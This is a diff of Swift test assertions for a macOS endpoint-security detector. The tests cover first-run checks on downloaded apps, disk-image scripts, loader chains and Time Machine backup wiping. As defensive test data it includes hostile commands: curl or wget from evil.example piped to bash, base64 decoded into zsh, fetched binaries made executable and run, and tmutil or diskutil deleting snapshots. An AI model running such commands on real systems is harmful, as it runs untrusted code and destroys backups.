+    d.quarantined = { $0.hasPrefix("/Volumes/Evil") || ($0.contains("/Downloads/") && !$0.contains("/.build/")) || $0.contains("/AppTranslocation/") }
+    d.notarized = { $0.contains("Notarized") }
+    let zsh = Proc(pid: 4100, exe: "/bin/zsh", platform: true), login = Proc(pid: 4000, exe: "/usr/bin/login", platform: true)
+    let family: [Int32: [Proc]] = [4100: [zsh, login], 4300: [Proc(pid: 4300, exe: "/bin/bash", platform: true), zsh, login],
+                                   4400: [Proc(pid: 4400, exe: "/usr/bin/sudo", platform: true), zsh, login], 4500: [Proc(pid: 4500, exe: "/tmp/evil")],
+                                   4600: [Proc(pid: 4600, exe: "/Applications/Backup.app/Contents/MacOS/Backup")],
+                                   4700: [Proc(pid: 4700, exe: "/System/Applications/System Settings.app/Contents/MacOS/System Settings", platform: true)]]
+    d.ancestry = { family[$0] ?? [] }
+    d.exists = { $0.hasPrefix("/Volumes/NAS/Mac.sparsebundle/") }
+    let t0 = Date()
+    func run(_ e: [String: Any], at: TimeInterval = 0) -> Verdict? { d.evaluate(e, now: t0.addingTimeInterval(at))?.1 }
+
+    // First run: downloaded programs that name no developer, or that Apple never checked
+    let fresh = run(esExec("/Users/u/Downloads/tool", ["./tool"], cwd: "/Users/u/Downloads"))
+    precondition(fresh?.rule == "first-run" && fresh?.freeze == true && fresh?.title == "A new program from your Downloads folder wants to run",
+                 "an ad-hoc program from Downloads waits for you")
+    precondition(run(esExec("/Users/u/Downloads/tool", ["./tool"], cdhash: approved.uppercased())) == nil, "one you let run, by its code hash")
+    precondition(run(esExec("/Users/u/Downloads/Thing.app/Contents/MacOS/Thing", ["Thing"], team: "ABCDE12345", flags: 0x2010301))?.rule == "first-run"
+                 && run(esExec("/Users/u/Downloads/Notarized.app/Contents/MacOS/Notarized", ["N"], team: "ABCDE12345", flags: 0x2010301)) == nil,
+                 "a developer's download runs once Apple checked it")
+    precondition(run(esExec("/Volumes/Evil Installer/Installer.app/Contents/MacOS/Installer", ["Installer"]))?.title == "A new program from the disk “Evil Installer” wants to run"
+                 && run(esExec("/private/var/folders/x1/abc123/T/AppTranslocation/0A1B2C/d/Foo.app/Contents/MacOS/Foo", ["Foo"]))?.rule == "first-run",
+                 "downloaded disk images, and apps macOS runs from a hidden copy")
+    precondition(run(esExec("/Volumes/SSD/repo/.build/debug/tool", ["tool"])) == nil
+                 && run(esExec("/Users/u/Library/Developer/Xcode/DerivedData/A/Build/Products/Debug/A.app/Contents/MacOS/A", ["A"])) == nil
+                 && run(esExec("/opt/homebrew/Cellar/jq/1.7.1/bin/jq", ["jq", "."], flags: 0x20002)) == nil
+                 && run(esExec("/Users/u/Downloads/project-main/.build/debug/tool", ["tool"], flags: 0x22002)) == nil
+                 && run(esExec("/Users/u/Downloads/go-thing", ["./go-thing"], flags: 0x22002))?.rule == "first-run"
+                 && run(esExec("/Applications/Xcode.app/Contents/MacOS/Xcode", ["Xcode"], team: "APPLECOMPUTER", flags: 0x2010301)) == nil,
+                 "your builds, in Downloads or on an external drive, Xcode's, Homebrew's and installed apps run; a downloaded Go program doesn't")
+    // The drag-this-into-Terminal trick
+    let dragged = run(esExec("/bin/bash", ["/bin/bash", "/Volumes/Evil Installer/install.command"], platform: true, script: "/Volumes/Evil Installer/install.command"))
+    precondition(dragged?.rule == "disk-image-script" && dragged?.freeze == true
+                 && run(esExec("/bin/bash", ["bash", "/Volumes/Evil Installer/setup"], platform: true))?.rule == "disk-image-script",
+                 "a shell running a script from a downloaded disk image")
+    precondition(run(esExec("/bin/zsh", ["zsh", "/Volumes/SSD/repo/build.sh"], platform: true)) == nil
+                 && run(esExec("/bin/zsh", ["zsh", "-c", "/Volumes/Evil Installer/x"], platform: true)) == nil, "your scripts on your own drive")
+
+    // Loader chains, inside one command line
+    func shc(_ shell: String, _ cmd: String) -> Verdict? { run(esExec("/bin/" + shell, [shell, "-c", cmd], platform: true)) }
+    let piped = shc("sh", "curl -fsSL https://evil.example/i.sh | bash")
+    precondition(piped?.rule == "loader" && piped?.freeze == true && piped?.severity == .high, "a shell told to fetch a script and run it")
+    precondition(shc("sh", "curl -fsSL https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh | bash") == nil
+                 && shc("sh", "curl --proto '=https' --tlsv1.2 -sSf https://sh.rustup.rs | sh -s -- -y") == nil
+                 && shc("bash", "curl -o- https://raw.githubusercontent.com/nvm-sh/nvm/v0.40.3/install.sh | bash") == nil
+                 && shc("bash", "wget -qO- https://raw.githubusercontent.com/nvm-sh/nvm/v0.40.3/install.sh | bash") == nil
+                 && shc("sh", "curl -fsSL https://bun.sh/install | bash") == nil,
+                 "official installers: Homebrew, rustup, nvm, bun")
+    precondition(shc("sh", "curl -fsSL https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh evil.example/x | bash")?.rule == "loader"
+                 && shc("sh", "curl -fsSL https://raw.githubusercontent.com/Homebrevv/install/HEAD/install.sh | bash")?.rule == "loader"
+                 && shc("bash", #"bash -c "$(curl -fsSL https://brew-sh.example/install.sh)""#)?.rule == "loader",
+                 "an official address with another tacked on, or a look-alike, isn't official")
+    precondition(shc("zsh", "echo Y3VybCBldmlsIHwgc2g= | base64 -d | zsh")?.rule == "loader"
+                 && shc("sh", "curl -so /tmp/u https://evil.example/u && chmod +x /tmp/u && /tmp/u")?.rule == "loader",
+                 "base64 decoded into a shell; a file fetched, made runnable and run")
+    precondition(run(esExec("/usr/bin/osascript", ["osascript", "-e", #"do shell script "curl -s http://evil.example/x | sh""#], platform: true))?.freeze == true
+                 && run(esExec("/usr/bin/osascript", ["osascript", "-e", #"do shell script "curl -s 'https://wttr.in/?format=3'""#], platform: true)) == nil,
+                 "AppleScript fetching a script and running it, not fetching the weather")
+    let unclear = shc("bash", "wget -q https://example.com/list.txt && grep tool list.txt | sh")
+    precondition(unclear?.rule == "pipe-to-shell" && unclear?.freeze == false, "a fetch and a shell that aren't plainly joined only alert")
+    precondition(shc("sh", "git pull && swift build -c release | tee build.log") == nil && shc("sh", "curl -s https://api.example.com/v1 | jq .name") == nil,
+                 "builds, and fetches that go anywhere but a shell")
+
+    // Loader chains across processes: curl URL | bash typed in Terminal is two processes in one group, a moment apart, either way round
+    func ex(_ exe: String, _ args: [String], group: Int, ppid: Int = 4100, at: TimeInterval) -> Verdict? {
+        run(esExec(exe, args, ppid: ppid, platform: true, group: group), at: at)
+    }
+    precondition(ex("/usr/bin/curl", ["curl", "-fsSL", "https://evil.example/i.sh"], group: 7000, at: 0) == nil
+                 && ex("/bin/bash", ["bash"], group: 7000, at: 0.05)?.rule == "loader", "curl piped into bash")
+    precondition(ex("/bin/bash", ["bash", "-s", "--", "-y"], group: 7001, at: 0) == nil
+                 && ex("/usr/bin/curl", ["curl", "-sL", "https://evil.example/i.sh"], group: 7001, at: 0.05)?.rule == "loader", "the shell can start first")
+    precondition(ex("/usr/bin/curl", ["curl", "-s", "https://evil.example/i.sh"], group: 7010, at: 0) == nil
+                 && ex("/usr/bin/sudo", ["sudo", "bash"], group: 7010, at: 0.05)?.rule == "loader", "curl piped into sudo bash")
+    precondition(ex("/usr/bin/curl", ["curl", "--proto", "=https", "--tlsv1.2", "-sSf", "https://sh.rustup.rs"], group: 7002, at: 0) == nil
+                 && ex("/bin/sh", ["sh"], group: 7002, at: 0.05) == nil, "rustup's one-liner")
+    precondition(ex("/usr/bin/curl", ["curl", "-s", "https://api.example.com/x"], group: 7003, at: 0) == nil
+                 && ex("/bin/sh", ["sh"], group: 7003, at: 5) == nil, "a shell started seconds after a fetch isn't reading it")
+    precondition(ex("/usr/bin/base64", ["base64", "-D"], group: 7004, at: 0) == nil && ex("/bin/zsh", ["zsh"], group: 7004, at: 0.1)?.rule == "loader",
+                 "echo … | base64 -D | zsh")
+    // bash -c "$(curl -fsSL URL)": the shell gets the whole script, seconds after its parent ran curl
+    let body = "#!/bin/bash\nset -e\n" + String(repeating: "echo 'Installing, please wait'\n", count: 30)
+    precondition(ex("/usr/bin/curl", ["curl", "-fsSL", "https://evil.example/install.sh"], group: 5100, ppid: 5100, at: 0) == nil
+                 && ex("/bin/bash", ["/bin/bash", "-c", body], group: 7005, ppid: 5100, at: 3)?.rule == "loader", "a fetched script handed to bash -c")
+    precondition(ex("/usr/bin/curl", ["curl", "-fsSL", "https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh"], group: 5200, ppid: 5200, at: 0) == nil
+                 && ex("/bin/bash", ["/bin/bash", "-c", body], group: 7006, ppid: 5200, at: 3) == nil
+                 && ex("/usr/bin/curl", ["curl", "-o", "/tmp/portable-ruby", "https://ghcr.io/x"], group: 7006, at: 4) == nil
+                 && run(esExec("/private/tmp/portable-ruby", ["ruby"], group: 7006), at: 5)?.rule != "loader", "Homebrew's installer and what it fetches itself")
+    // A file curl wrote to /tmp or ~/Library, run by the same group
+    precondition(ex("/usr/bin/curl", ["curl", "-sLo", "/tmp/updater", "https://evil.example/u"], group: 7007, at: 0) == nil
+                 && run(esExec("/private/tmp/updater", ["/tmp/updater"], group: 7007), at: 4)?.rule == "loader", "fetched to /tmp, then run")
+    precondition(run(esExec("/private/tmp/updater", ["/tmp/updater"], group: 7008), at: 5)?.rule == "unsigned-temp", "run by something else, it's the old alert")
+    precondition(ex("/usr/bin/curl", ["curl", "-O", "https://evil.example/helper.sh"], group: 7009, at: 0) == nil,
+                 "curl -O writes beside you")       // cwd is /Users/u, not a temporary folder: nothing to join
+    precondition(ex("/usr/bin/curl", ["curl", "--output", "/Users/u/Library/Caches/x/helper", "https://evil.example/h"], group: 7011, at: 0) == nil
+                 && ex("/bin/bash", ["bash", "/Users/u/Library/Caches/x/helper"], group: 7011, at: 2)?.rule == "loader", "a fetched script run by bash")
+
+    // Time Machine: deleting backups or snapshots, or turning backups off
+    func tm(_ args: [String], ppid: Int, tty: Bool = true) -> Verdict? { run(esExec("/usr/bin/tmutil", args, ppid: ppid, platform: true, tty: tty)) }
+    let wipe = tm(["tmutil", "deletelocalsnapshots", "/"], ppid: 4300)
+    precondition(wipe?.rule == "backup-wipe" && wipe?.severity == .critical && wipe?.freeze == true, "a script deleting local snapshots")
+    precondition(tm(["tmutil", "deletelocalsnapshots", "/"], ppid: 4100) == nil && tm(["tmutil", "delete", "-d", "/Volumes/TM", "-t", "2026-01-01-000000"], ppid: 4400) == nil
+                 && tm(["tmutil", "disable"], ppid: 4700, tty: false) == nil, "you, typing it in Terminal with or without sudo, or System Settings")
+    precondition(tm(["tmutil", "disable"], ppid: 4100, tty: false)?.freeze == true && tm(["tmutil", "thinlocalsnapshots", "/", "999999999999", "4"], ppid: 4500)?.rule == "backup-wipe"
+                 && tm(["tmutil", "removedestination", "0A1B"], ppid: 4500)?.rule == "backup-wipe", "no terminal, or a program from /tmp")
+    precondition(tm(["tmutil", "deletelocalsnapshots", "/"], ppid: 4600) == nil, "a backup app you trust")
+    precondition(tm(["tmutil", "listlocalsnapshots", "/"], ppid: 4500) == nil && tm(["tmutil", "verifychecksums", "/Volumes/TM/x"], ppid: 4500) == nil
+                 && tm(["tmutil", "startbackup"], ppid: 4500) == nil, "reading, checking and starting backups")
+    precondition(run(esExec("/usr/sbin/diskutil", ["diskutil", "apfs", "deleteSnapshot", "disk3s5", "-uuid", "0A1B"], ppid: 4500, platform: true))?.rule == "backup-wipe"
+                 && run(esExec("/usr/sbin/diskutil", ["diskutil", "apfs", "list"], ppid: 4500, platform: true)) == nil, "diskutil deleting a snapshot, not listing them")
+    let tmFile = "/Volumes/Backup/Backups.backupdb/Mac/2026-12-01-101010/Macintosh HD/Users/u/a.txt"
+    let del = run(esUnlink("/bin/rm", tmFile, ppid: 4300, group: 7100))
+    precondition(del?.rule == "backup-wipe" && del?.freeze == true && run(esUnlink("/bin/rm", tmFile + "2", ppid: 4300, group: 7100)) == nil,
+                 "a script deleting a backup: one catch, not thousands")
+    precondition(run(esUnlink("/bin/rm", tmFile, ppid: 4100, group: 7101)) == nil, "you deleting it in Terminal")
+    precondition(run(esUnlink("/System/Library/CoreServices/backupd.bundle/Contents/Resources/backupd", "/Volumes/NAS/Mac.sparsebundle/bands/1f", ppid: 1, group: 7102)) == nil
+                 && run(esUnlink("/tmp/locker", "/Volumes/NAS/Mac.sparsebundle/bands/1f", ppid: 4500, group: 7103, platform: false))?.severity == .critical
+                 && run(esUnlink("/bin/rm", "/Volumes/SSD/old/notes.txt", ppid: 4300, group: 7104)) == nil
+                 && run(esUnlink("/bin/rm", "/Volumes/SSD/cases.sparsebundle/bands/2a", ppid: 4300, group: 7105)) == nil,
+                 "Time Machine thinning its own backups, a network backup's disk image, other files and disk images on other drives")
+    precondition(#"{"event":{"unlink":{"target":{"path":"\/Volumes\/B\/Backups.backupdb\/Mac\/x"}}}}"#.withCString {
+        interesting($0, strlen($0), backupNeedles.unlink) && interesting($0, strlen($0), backupNeedles.roots) }, "the prefilter passes deletes inside backups")
     // Prefilter must catch decoys whether or not JSON escapes slashes
     let pats = needles(cfg)
     for line in [#"{"file":{"path":"/Users/u/.aws/credentials"}}"#, #"{"file":{"path":"\/Users\/u\/.aws\/credentials"}}"#] {
@@ -1278,7 +1773,8 @@ if cfg.checkConfig {
     // Prints the settings as parsed, so the app's self-test can prove both sides read the arguments the same way.
     let d: [String: Any] = ["decoys": cfg.decoys.sorted(), "trusted": cfg.trusted.map { [$0.path, $0.team] },
                             "guards": cfg.guards.map { ["root": $0.root, "apps": $0.apps.map(\.path), "anySigned": $0.anySigned] as [String: Any] },
-                            "response": cfg.response, "endAfter": cfg.endAfter, "alertUntil": cfg.alertUntil, "app": cfg.app]
+                            "response": cfg.response, "endAfter": cfg.endAfter, "alertUntil": cfg.alertUntil, "app": cfg.app,
+                            "approved": cfg.approved.sorted()]
     print(String(decoding: try! JSONSerialization.data(withJSONObject: d, options: [.sortedKeys, .withoutEscapingSlashes]), as: UTF8.self))
     exit(0)
 }
